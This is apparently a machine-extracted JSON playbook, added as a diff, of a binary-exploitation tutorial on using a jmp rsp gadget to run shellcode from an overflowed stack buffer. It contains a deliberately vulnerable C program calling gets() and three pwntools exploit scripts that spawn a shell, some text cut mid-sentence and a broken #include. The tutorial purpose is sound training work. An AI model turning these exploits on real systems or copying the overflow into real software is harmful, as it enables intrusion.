@@ -1,0 +1,223 @@
+{
+  "id": "ir0nstone-cybersec-notes-366590ff9a15",
+  "technique_id": "TECH-3C7E03BEE93F9349",
+  "name": "Using RSP",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Unknown",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "{% file src=\"../../../.gitbook/assets/rsp\\_shellcode.zip\" caption=\"Shellcode with RSP\" %} You can ignore most of it as it's mostly there to accomodate the existence of jmp rsp - we don't actually want it called, so there's a negative if statement. {% hint style=\"info\" %} The chance of jmp esp gadgets existing in the binary are incredible low, but what you often do instead is find a _sequence of bytes that code for jmp rsp_ and jump there - jmp rsp is \\xff\\xe4 in shellcode, so if there's is any part of the executable section with bytes in this order, they can be used as if they are a jmp rsp. {% endhint %}",
+  "concept": "{% file src=\"../../../.gitbook/assets/rsp\\_shellcode.zip\" caption=\"Shellcode with RSP\" %} You can ignore most of it as it's mostly there to accomodate the existence of jmp rsp - we don't actually want it called, so there's a negative if statement. {% hint style=\"info\" %} The chance of jmp esp gadgets existing in the binary are incredible low, but what you often do instead is find a _sequence of bytes that code for jmp rsp_ and jump there - jmp rsp is \\xff\\xe4 in shellcode, so if there's is any part of the executable section with bytes in this order, they can be used as if they are a jmp rsp. {% endhint %}",
+  "objective": "Reproduce the documented solution for Using RSP and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Source",
+    "Solution",
+    "Limited Space"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "ir0nstone/cybersec-notes",
+    "url": "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/reliable-shellcode/using-rsp.md",
+    "author": "ir0nstone",
+    "license": "GPL",
+    "path": "binexp/stack/reliable-shellcode/using-rsp.md",
+    "commit": "9606cbb4d8cbef2cc7f33cc85e3391d218e576fa",
+    "retrieved_at": "2026-11-26T11:51:09.867743+00:00",
+    "content_sha256": "581616e0a16fcdca55665d3b4486c91938e44bfd2558b56b51052afa6c160eb6",
+    "usage_note": "Derived methodology; source repository license: GPL.",
+    "playbook_sha256": "d71cec07a756a95c6ac46b22757a2397986f07ff4735d2bc13727e3062d52bfd",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 3,
+      "passed": 3,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/reliable-shellcode/using-rsp.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ir0nstone/cybersec-notes/blob/9606cbb4d8cbef2cc7f33cc85e3391d218e576fa/binexp/stack/reliable-shellcode/using-rsp.md"
+  ],
+  "source_repository": "ir0nstone/cybersec-notes",
+  "author": "ir0nstone",
+  "license": "GPL",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/3 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T11:51:09.867762+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Using RSP",
+      "general",
+      "Unknown"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "source",
+      "phase": "exploitation",
+      "title": "Source",
+      "action": "{% file src=\"../../../.gitbook/assets/rsp\\_shellcode.zip\" caption=\"Shellcode with RSP\" %} You can ignore most of it as it's mostly there to accomodate the existence of jmp rsp - we don't actually want it called, so there's a negative if statement. {% hint style=\"info\" %} The chance of jmp esp gadgets existing in the binary are incredible low, but what you often do instead is find a _sequence of bytes that code for jmp rsp_ and jump there - jmp rsp is \\xff\\xe4 in shellcode, so if there's is any p",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n\nint test = 0;\n\nint main() {\n    char input[100];\n\n    puts(\"Get me with shellcode and RSP!\");\n    gets(input);\n\n    if(test) {\n        asm(\"jmp *%rsp\");\n        return 0;\n    }\n    else {\n        return 0;\n    }\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "Perform the documented Solution step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln')\np = process()\n\n# we use elf.search() because we don't need those instructions directly,\n# just anu sequence of \\xff\\xe4\njmp_rsp = next(elf.search(asm('jmp rsp')))\n\npayload = flat(\n    'A' * 120,                # padding\n    jmp_rsp,                 # RSP will be pointing to shellcode, so we jump there\n    asm(shellcraft.sh())     # place the shellcode\n)\n\np.sendlineafter('RSP!\\n', payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Limited Space",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "limited-space",
+      "phase": "analysis",
+      "title": "Limited Space",
+      "action": "You won't always have enough overflow - perhaps you'll only have 7 or 8 bytes. What you can do in this scenario is make the shellcode after the RIP equivalent to something like Where 0x20 is the offset between the current value of RSP and the start of the buffer. In the buffer itself, we put the main shellcode. Let's try that! The 10 is just a placeholder. Once we hit the pause(), we attach with radare2 and set a breakpoint on the ret, then continue. Once we hit it, we find the beginning of the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln')\np = process()\n\njmp_rsp = next(elf.search(asm('jmp rsp')))\n\npayload = b'A' * 120\npayload += p64(jmp_rsp)\npayload += asm('''\n    sub rsp, 10;\n    jmp rsp;\n''')\n\npause()\np.sendlineafter('RSP!\\n', payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "sub rsp, 0x20\njmp rsp",
+      "next_step": "Solution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-2",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "We successfully pivoted back to our shellcode - and because all our addresses are relative, it's completely reliable! ASLR beaten with pure shellcode. {% hint style=\"warning\" %} This is harder with PIE as the location of jmp rsp will change, so you might have to leak PIE base! {% endhint %}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln')\np = process()\n\njmp_rsp = next(elf.search(asm('jmp rsp')))\n\npayload = asm(shellcraft.sh())\npayload = payload.ljust(120, b'A')\npayload += p64(jmp_rsp)\npayload += asm('''\n    sub rsp, 128;\n    jmp rsp;\n''')        # 128 we found with r2\n\np.sendlineafter('RSP!\\n', payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "source",
+      "phase": "exploitation",
+      "title": "Source",
+      "action": "{% file src=\"../../../.gitbook/assets/rsp\\_shellcode.zip\" caption=\"Shellcode with RSP\" %} You can ignore most of it as it's mostly there to accomodate the existence of jmp rsp - we don't actually want it called, so there's a negative if statement. {% hint style=\"info\" %} The chance of jmp esp gadgets existing in the binary are incredible low, but what you often do instead is find a _sequence of bytes that code for jmp rsp_ and jump there - jmp rsp is \\xff\\xe4 in shellcode, so if there's is any p",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n\nint test = 0;\n\nint main() {\n    char input[100];\n\n    puts(\"Get me with shellcode and RSP!\");\n    gets(input);\n\n    if(test) {\n        asm(\"jmp *%rsp\");\n        return 0;\n    }\n    else {\n        return 0;\n    }\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "Perform the documented Solution step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln')\np = process()\n\n# we use elf.search() because we don't need those instructions directly,\n# just anu sequence of \\xff\\xe4\njmp_rsp = next(elf.search(asm('jmp rsp')))\n\npayload = flat(\n    'A' * 120,                # padding\n    jmp_rsp,                 # RSP will be pointing to shellcode, so we jump there\n    asm(shellcraft.sh())     # place the shellcode\n)\n\np.sendlineafter('RSP!\\n', payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Limited Space",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "limited-space",
+      "phase": "analysis",
+      "title": "Limited Space",
+      "action": "You won't always have enough overflow - perhaps you'll only have 7 or 8 bytes. What you can do in this scenario is make the shellcode after the RIP equivalent to something like Where 0x20 is the offset between the current value of RSP and the start of the buffer. In the buffer itself, we put the main shellcode. Let's try that! The 10 is just a placeholder. Once we hit the pause(), we attach with radare2 and set a breakpoint on the ret, then continue. Once we hit it, we find the beginning of the",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln')\np = process()\n\njmp_rsp = next(elf.search(asm('jmp rsp')))\n\npayload = b'A' * 120\npayload += p64(jmp_rsp)\npayload += asm('''\n    sub rsp, 10;\n    jmp rsp;\n''')\n\npause()\np.sendlineafter('RSP!\\n', payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "sub rsp, 0x20\njmp rsp",
+      "next_step": "Solution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-2",
+      "phase": "exploitation",
+      "title": "Solution",
+      "action": "We successfully pivoted back to our shellcode - and because all our addresses are relative, it's completely reliable! ASLR beaten with pure shellcode. {% hint style=\"warning\" %} This is harder with PIE as the location of jmp rsp will change, so you might have to leak PIE base! {% endhint %}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\nelf = context.binary = ELF('./vuln')\np = process()\n\njmp_rsp = next(elf.search(asm('jmp rsp')))\n\npayload = asm(shellcraft.sh())\npayload = payload.ljust(120, b'A')\npayload += p64(jmp_rsp)\npayload += asm('''\n    sub rsp, 128;\n    jmp rsp;\n''')        # 128 we found with r2\n\np.sendlineafter('RSP!\\n', payload)\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file",
+    "radare2"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T11:51:10.147741+00:00",
+  "updated_at": "2026-11-26T11:51:10.147755+00:00"
+}
